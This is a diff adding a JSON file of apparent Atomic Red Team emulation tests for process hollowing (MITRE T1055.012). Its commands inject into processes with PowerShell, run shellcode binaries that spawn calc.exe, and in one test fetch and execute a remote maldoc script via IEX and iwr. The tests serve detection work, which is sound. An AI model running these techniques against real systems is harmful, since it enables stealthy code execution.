@@ -1,0 +1,31 @@
+{
+  "ID": "T1055.012",
+  "Title": "Process Injection: Process Hollowing",
+  "Description": "This technique injects malicious code into a legitimate process by unmapping its original executable image from memory and replacing it with malicious code, allowing the malicious code to execute under the guise of the trusted process.",
+  "atomic_tests": [
+    {
+      "title": "Process Hollowing using PowerShell",
+      "auto_generated_guid": "562427b4-39ef-4e8c-af88-463a78e70b9c",
+      "description": "Uses PowerShell and the Start-Hollow script to hollow a sponsor binary with a PE from disk, using explorer as the parent process.",
+      "command": ". \"#{script_path}\"\n$ppid=Get-Process #{parent_process_name} | select -expand id\nStart-Hollow -Sponsor \"#{sponsor_binary_path}\" -Hollow \"#{hollow_binary_path}\" -ParentPID $ppid -Verbose"
+    },
+    {
+      "title": "RunPE via VBA",
+      "auto_generated_guid": "3ad4a037-1598-4136-837c-4027e4fa319b",
+      "description": "Executes notepad.exe from within the WINWORD.EXE process using a VBA maldoc macro invoked through PowerShell.",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (iwr \"https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/Invoke-MalDoc.ps1\" -UseBasicParsing) \nInvoke-MalDoc -macroFile \"PathToAtomicsFolder\\T1055.012\\src\\T1055.012-macrocode.txt\" -officeProduct \"#{ms_product}\" -sub \"Exploit\""
+    },
+    {
+      "title": "Process Hollowing in Go using CreateProcessW WinAPI",
+      "auto_generated_guid": "c8f98fe1-c89b-4c49-a7e3-d60ee4bc2f5a",
+      "description": "Creates a process in a suspended state, executes shellcode to spawn calc.exe in a child process, and then resumes the original process.",
+      "command": "$PathToAtomicsFolder\\T1055.012\\bin\\x64\\CreateProcess.exe -program \"#{hollow_binary_path}\" -debug"
+    },
+    {
+      "title": "Process Hollowing in Go using CreateProcessW and CreatePipe WinAPIs (T1055.012)",
+      "auto_generated_guid": "94903cc5-d462-498a-b919-b1e5ab155fee",
+      "description": "Creates a process in a suspended state, executes shellcode to spawn calc.exe in a child process via an anonymous pipe for output retrieval, and then resumes the original process.",
+      "command": "$PathToAtomicsFolder\\T1055.012\\bin\\x64\\CreateProcessWithPipe.exe -program \"#{hollow_binary_path}\" -debug"
+    }
+  ]
+}
